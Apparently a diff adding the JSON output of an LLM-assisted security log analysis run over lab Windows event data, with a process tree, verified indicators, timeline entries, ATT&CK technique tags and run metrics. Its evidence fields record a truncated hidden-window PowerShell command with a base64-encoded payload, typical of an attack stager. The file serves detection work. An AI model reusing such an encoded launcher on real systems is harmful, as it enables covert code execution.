+        "label": "sihost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4647"]
+      },
+      {
+        "id": "{b34bc01c-230d-5f69-f800-000000000900}",
+        "label": "WindowsInternal.ComposableShell.Experiences.TextInput.InputApp.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4648"]
+      },
+      {
+        "id": "{b34bc01c-22f6-5f69-f600-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4649"]
+      },
+      {
+        "id": "{b34bc01c-2270-5f69-3a00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4650"]
+      },
+      {
+        "id": "{b34bc01c-22ad-5f69-b200-000000000900}",
+        "label": "ctfmon.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4651"]
+      },
+      {
+        "id": "{b34bc01c-22ac-5f69-b100-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4652"]
+      },
+      {
+        "id": "{b34bc01c-22a4-5f69-9a00-000000000900}",
+        "label": "fontdrvhost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4653"]
+      },
+      {
+        "id": "{b34bc01c-22a4-5f69-9900-000000000900}",
+        "label": "dwm.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4654"]
+      },
+      {
+        "id": "{b34bc01c-229c-5f69-9100-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4655"]
+      },
+      {
+        "id": "{b34bc01c-2285-5f69-8000-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4656"]
+      },
+      {
+        "id": "{b34bc01c-2272-5f69-5700-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4657"]
+      },
+      {
+        "id": "{b34bc01c-2271-5f69-5100-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4659"]
+      },
+      {
+        "id": "{b34bc01c-2271-5f69-4a00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4660"]
+      },
+      {
+        "id": "{b34bc01c-2271-5f69-4800-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4661"]
+      },
+      {
+        "id": "{b34bc01c-2270-5f69-4000-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4662"]
+      },
+      {
+        "id": "{b34bc01c-2270-5f69-3e00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4663"]
+      },
+      {
+        "id": "{b34bc01c-2270-5f69-3d00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4664"]
+      },
+      {
+        "id": "{b34bc01c-2270-5f69-3c00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4665"]
+      },
+      {
+        "id": "{b34bc01c-2270-5f69-3b00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4666"]
+      },
+      {
+        "id": "{b34bc01c-2270-5f69-3900-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4667"]
+      },
+      {
+        "id": "{b34bc01c-226f-5f69-3400-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4668"]
+      },
+      {
+        "id": "{b34bc01c-226f-5f69-3300-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4669"]
+      },
+      {
+        "id": "{b34bc01c-226f-5f69-2f00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4670"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-2d00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4671"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-2b00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4672"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-2700-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4673"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-2200-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4674"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-2100-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4675"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-1f00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4676"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-1e00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4677"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-1c00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4678"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-1b00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4679"]
+      },
+      {
+        "id": "{b34bc01c-226c-5f69-1a00-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4680"]
+      },
+      {
+        "id": "{b34bc01c-226b-5f69-1600-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4681"]
+      },
+      {
+        "id": "{b34bc01c-226b-5f69-1400-000000000900}",
+        "label": "dwm.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4682"]
+      },
+      {
+        "id": "{b34bc01c-226b-5f69-1100-000000000900}",
+        "label": "svchost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4683"]
+      },
+      {
+        "id": "{b34bc01c-226b-5f69-0f00-000000000900}",
+        "label": "fontdrvhost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4684"]
+      },
+      {
+        "id": "{b34bc01c-226b-5f69-0e00-000000000900}",
+        "label": "fontdrvhost.exe",
+        "badges": [],
+        "children": [],
+        "event_refs": ["E4685"]
+      }
+    ],
+    "verification": {
+      "iocs": [
+        {
+          "kind": "ipv4",
+          "field": null,
+          "value": "172.18.39.5",
+          "status": "verified",
+          "event_ref": null,
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "file_hashes_sha256",
+          "field": null,
+          "value": "A8A4C4719113B071BB50D67F6E12C188B92C70EEAFDFCD6F5DA69B6AAA99A7FD",
+          "status": "verified",
+          "event_ref": null,
+          "status_case": "verified",
+          "technique_id": null
+        }
+      ],
+      "rates": {
+        "iocs": {
+          "case": {
+            "total": 2.0,
+            "partial": 0.0,
+            "verified": 2.0,
+            "unverified": 0.0,
+            "verified_rate": 1.0,
+            "supported_rate": 1.0,
+            "verified_normalized": 0.0
+          },
+          "selected": {
+            "total": 2.0,
+            "partial": 0.0,
+            "verified": 2.0,
+            "unverified": 0.0,
+            "verified_rate": 1.0,
+            "supported_rate": 1.0,
+            "verified_normalized": 0.0
+          }
+        },
+        "scope": {
+          "case": {
+            "total": 3.0,
+            "partial": 0.0,
+            "verified": 3.0,
+            "unverified": 0.0,
+            "verified_rate": 1.0,
+            "supported_rate": 1.0,
+            "verified_normalized": 0.0
+          },
+          "selected": {
+            "total": 3.0,
+            "partial": 0.0,
+            "verified": 3.0,
+            "unverified": 0.0,
+            "verified_rate": 1.0,
+            "supported_rate": 1.0,
+            "verified_normalized": 0.0
+          }
+        },
+        "evidence": {
+          "case": {
+            "total": 3.0,
+            "partial": 0.0,
+            "verified": 2.0,
+            "unverified": 1.0,
+            "verified_rate": 0.6666666666666666,
+            "supported_rate": 0.6666666666666666,
+            "verified_normalized": 0.0
+          },
+          "selected": {
+            "total": 3.0,
+            "partial": 0.0,
+            "verified": 2.0,
+            "unverified": 1.0,
+            "verified_rate": 0.6666666666666666,
+            "supported_rate": 0.6666666666666666,
+            "verified_normalized": 0.0
+          }
+        },
+        "timeline": {
+          "case": {
+            "total": 9.0,
+            "partial": 0.0,
+            "verified": 9.0,
+            "unverified": 0.0,
+            "verified_rate": 1.0,
+            "supported_rate": 1.0,
+            "verified_normalized": 0.0
+          },
+          "selected": {
+            "total": 9.0,
+            "partial": 0.0,
+            "verified": 9.0,
+            "unverified": 0.0,
+            "verified_rate": 1.0,
+            "supported_rate": 1.0,
+            "verified_normalized": 0.0
+          }
+        },
+        "command_lines": {
+          "case": {
+            "total": 2.0,
+            "partial": 0.0,
+            "verified": 0.0,
+            "unverified": 1.0,
+            "verified_rate": 0.5,
+            "supported_rate": 0.5,
+            "verified_normalized": 1.0
+          },
+          "selected": {
+            "total": 2.0,
+            "partial": 0.0,
+            "verified": 0.0,
+            "unverified": 1.0,
+            "verified_rate": 0.5,
+            "supported_rate": 0.5,
+            "verified_normalized": 1.0
+          }
+        }
+      },
+      "scope": [
+        {
+          "kind": "host",
+          "field": null,
+          "value": "WORKSTATION5.theshire.local",
+          "status": "verified",
+          "event_ref": null,
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "host",
+          "field": null,
+          "value": "MORDORDC.theshire.local",
+          "status": "verified",
+          "event_ref": null,
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "account",
+          "field": null,
+          "value": "THESHIRE\\pgustavo",
+          "status": "verified",
+          "event_ref": null,
+          "status_case": "verified",
+          "technique_id": null
+        }
+      ],
+      "evidence": [
+        {
+          "kind": "evidence",
+          "field": "CommandLine",
+          "value": "\"C:\\\\windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\" -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAcwBpAE8ATgBUAEEAQgBMAGUALgBQAFMAVgBlAHIAUwBJAE8ATgAuAE0AQQBKAG8AUgAgAC0ARwBFACAAMwApAHsAJABDADMAMgAyAD0AWwByAGUAZgBdAC4AQQBzAHMARQBNAEIAbABZAC4ARwBlAHQAVAB5AHAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbmFhZ2U...",
+          "status": "unverified",
+          "event_ref": "E310",
+          "status_case": "unverified",
+          "technique_id": "T1059"
+        },
+        {
+          "kind": "evidence",
+          "field": "SubjectUserName",
+          "value": "pgustavo",
+          "status": "verified",
+          "event_ref": "E5209",
+          "status_case": "verified",
+          "technique_id": "T1078"
+        },
+        {
+          "kind": "evidence",
+          "field": "LogonType",
+          "value": "3",
+          "status": "verified",
+          "event_ref": "E5211",
+          "status_case": "verified",
+          "technique_id": "T1078"
+        }
+      ],
+      "timeline": [
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:58:57.771Z",
+          "status": "verified",
+          "event_ref": "E297",
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:58:57.802Z",
+          "status": "verified",
+          "event_ref": "E303",
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:58:57.805Z",
+          "status": "verified",
+          "event_ref": "E310",
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:58:57.880Z",
+          "status": "verified",
+          "event_ref": "E375",
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:59:08.817Z",
+          "status": "verified",
+          "event_ref": "E4199",
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:59:14.521Z",
+          "status": "verified",
+          "event_ref": "E4645",
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:59:14.904Z",
+          "status": "verified",
+          "event_ref": "E5209",
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:59:14.904Z",
+          "status": "verified",
+          "event_ref": "E5211",
+          "status_case": "verified",
+          "technique_id": null
+        },
+        {
+          "kind": "timeline",
+          "field": null,
+          "value": "2020-09-21T22:59:14.904Z",
+          "status": "verified",
+          "event_ref": "E5222",
+          "status_case": "verified",
+          "technique_id": null
+        }
+      ],
+      "command_lines": [
+        {
+          "kind": "command_line",
+          "field": null,
+          "value": "\"C:\\\\windows\\\\system32\\\\whoami.exe\" /user",
+          "status": "verified_normalized",
+          "event_ref": "E310",
+          "status_case": "verified_normalized",
+          "technique_id": null
+        },
+        {
+          "kind": "command_line",
+          "field": null,
+          "value": "\"C:\\\\windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\" -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAcwBpAE8ATgBUAEEAQgBMAGUALgBQAFMAVgBlAHIAUwBJAE8ATgAuAE0AQQBKAG8AUgAgAC0ARwBFACAAMwApAHsAJABDADMAMgAyAD0AWwByAGUAZgBdAC4AQQBzAHMARQBNAEIAbABZAC4ARwBlAHQAVAB5AHAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbmFhZ2U...",
+          "status": "unverified",
+          "event_ref": "E310",
+          "status_case": "unverified",
+          "technique_id": null
+        }
+      ],
+      "verified_refs_by_technique": { "T1078": ["E5209", "E5211"] }
+    },
+    "prompt_version": "analysis-v2"
+  },
+  "verification": {
+    "iocs": [
+      {
+        "kind": "ipv4",
+        "field": null,
+        "value": "172.18.39.5",
+        "status": "verified",
+        "event_ref": null,
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "file_hashes_sha256",
+        "field": null,
+        "value": "A8A4C4719113B071BB50D67F6E12C188B92C70EEAFDFCD6F5DA69B6AAA99A7FD",
+        "status": "verified",
+        "event_ref": null,
+        "status_case": "verified",
+        "technique_id": null
+      }
+    ],
+    "rates": {
+      "iocs": {
+        "case": {
+          "total": 2.0,
+          "partial": 0.0,
+          "verified": 2.0,
+          "unverified": 0.0,
+          "verified_rate": 1.0,
+          "supported_rate": 1.0,
+          "verified_normalized": 0.0
+        },
+        "selected": {
+          "total": 2.0,
+          "partial": 0.0,
+          "verified": 2.0,
+          "unverified": 0.0,
+          "verified_rate": 1.0,
+          "supported_rate": 1.0,
+          "verified_normalized": 0.0
+        }
+      },
+      "scope": {
+        "case": {
+          "total": 3.0,
+          "partial": 0.0,
+          "verified": 3.0,
+          "unverified": 0.0,
+          "verified_rate": 1.0,
+          "supported_rate": 1.0,
+          "verified_normalized": 0.0
+        },
+        "selected": {
+          "total": 3.0,
+          "partial": 0.0,
+          "verified": 3.0,
+          "unverified": 0.0,
+          "verified_rate": 1.0,
+          "supported_rate": 1.0,
+          "verified_normalized": 0.0
+        }
+      },
+      "evidence": {
+        "case": {
+          "total": 3.0,
+          "partial": 0.0,
+          "verified": 2.0,
+          "unverified": 1.0,
+          "verified_rate": 0.6666666666666666,
+          "supported_rate": 0.6666666666666666,
+          "verified_normalized": 0.0
+        },
+        "selected": {
+          "total": 3.0,
+          "partial": 0.0,
+          "verified": 2.0,
+          "unverified": 1.0,
+          "verified_rate": 0.6666666666666666,
+          "supported_rate": 0.6666666666666666,
+          "verified_normalized": 0.0
+        }
+      },
+      "timeline": {
+        "case": {
+          "total": 9.0,
+          "partial": 0.0,
+          "verified": 9.0,
+          "unverified": 0.0,
+          "verified_rate": 1.0,
+          "supported_rate": 1.0,
+          "verified_normalized": 0.0
+        },
+        "selected": {
+          "total": 9.0,
+          "partial": 0.0,
+          "verified": 9.0,
+          "unverified": 0.0,
+          "verified_rate": 1.0,
+          "supported_rate": 1.0,
+          "verified_normalized": 0.0
+        }
+      },
+      "command_lines": {
+        "case": {
+          "total": 2.0,
+          "partial": 0.0,
+          "verified": 0.0,
+          "unverified": 1.0,
+          "verified_rate": 0.5,
+          "supported_rate": 0.5,
+          "verified_normalized": 1.0
+        },
+        "selected": {
+          "total": 2.0,
+          "partial": 0.0,
+          "verified": 0.0,
+          "unverified": 1.0,
+          "verified_rate": 0.5,
+          "supported_rate": 0.5,
+          "verified_normalized": 1.0
+        }
+      }
+    },
+    "scope": [
+      {
+        "kind": "host",
+        "field": null,
+        "value": "WORKSTATION5.theshire.local",
+        "status": "verified",
+        "event_ref": null,
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "host",
+        "field": null,
+        "value": "MORDORDC.theshire.local",
+        "status": "verified",
+        "event_ref": null,
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "account",
+        "field": null,
+        "value": "THESHIRE\\pgustavo",
+        "status": "verified",
+        "event_ref": null,
+        "status_case": "verified",
+        "technique_id": null
+      }
+    ],
+    "evidence": [
+      {
+        "kind": "evidence",
+        "field": "CommandLine",
+        "value": "\"C:\\\\windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\" -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAcwBpAE8ATgBUAEEAQgBMAGUALgBQAFMAVgBlAHIAUwBJAE8ATgAuAE0AQQBKAG8AUgAgAC0ARwBFACAAMwApAHsAJABDADMAMgAyAD0AWwByAGUAZgBdAC4AQQBzAHMARQBNAEIAbABZAC4ARwBlAHQAVAB5AHAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbmFhZ2U...",
+        "status": "unverified",
+        "event_ref": "E310",
+        "status_case": "unverified",
+        "technique_id": "T1059"
+      },
+      {
+        "kind": "evidence",
+        "field": "SubjectUserName",
+        "value": "pgustavo",
+        "status": "verified",
+        "event_ref": "E5209",
+        "status_case": "verified",
+        "technique_id": "T1078"
+      },
+      {
+        "kind": "evidence",
+        "field": "LogonType",
+        "value": "3",
+        "status": "verified",
+        "event_ref": "E5211",
+        "status_case": "verified",
+        "technique_id": "T1078"
+      }
+    ],
+    "timeline": [
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:58:57.771Z",
+        "status": "verified",
+        "event_ref": "E297",
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:58:57.802Z",
+        "status": "verified",
+        "event_ref": "E303",
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:58:57.805Z",
+        "status": "verified",
+        "event_ref": "E310",
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:58:57.880Z",
+        "status": "verified",
+        "event_ref": "E375",
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:59:08.817Z",
+        "status": "verified",
+        "event_ref": "E4199",
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:59:14.521Z",
+        "status": "verified",
+        "event_ref": "E4645",
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:59:14.904Z",
+        "status": "verified",
+        "event_ref": "E5209",
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:59:14.904Z",
+        "status": "verified",
+        "event_ref": "E5211",
+        "status_case": "verified",
+        "technique_id": null
+      },
+      {
+        "kind": "timeline",
+        "field": null,
+        "value": "2020-09-21T22:59:14.904Z",
+        "status": "verified",
+        "event_ref": "E5222",
+        "status_case": "verified",
+        "technique_id": null
+      }
+    ],
+    "command_lines": [
+      {
+        "kind": "command_line",
+        "field": null,
+        "value": "\"C:\\\\windows\\\\system32\\\\whoami.exe\" /user",
+        "status": "verified_normalized",
+        "event_ref": "E310",
+        "status_case": "verified_normalized",
+        "technique_id": null
+      },
+      {
+        "kind": "command_line",
+        "field": null,
+        "value": "\"C:\\\\windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\" -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAcwBpAE8ATgBUAEEAQgBMAGUALgBQAFMAVgBlAHIAUwBJAE8ATgAuAE0AQQBKAG8AUgAgAC0ARwBFACAAMwApAHsAJABDADMAMgAyAD0AWwByAGUAZgBdAC4AQQBzAHMARQBNAEIAbABZAC4ARwBlAHQAVAB5AHAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbmFhZ2U...",
+        "status": "unverified",
+        "event_ref": "E310",
+        "status_case": "unverified",
+        "technique_id": null
+      }
+    ],
+    "verified_refs_by_technique": { "T1078": ["E5209", "E5211"] }
+  },
+  "error": null,
+  "metrics": {
+    "prompt_tokens": 3373,
+    "completion_tokens": 1426,
+    "cached_tokens": 0,
+    "reasoning_tokens": 38,
+    "embedding_tokens": 0,
+    "llm_latency_ms": 2321,
+    "total_latency_ms": 4212,
+    "cost_usd_equivalent": 0.000681,
+    "attempts": 1
+  },
+  "retrievals": [],
+  "feedback": null
+}
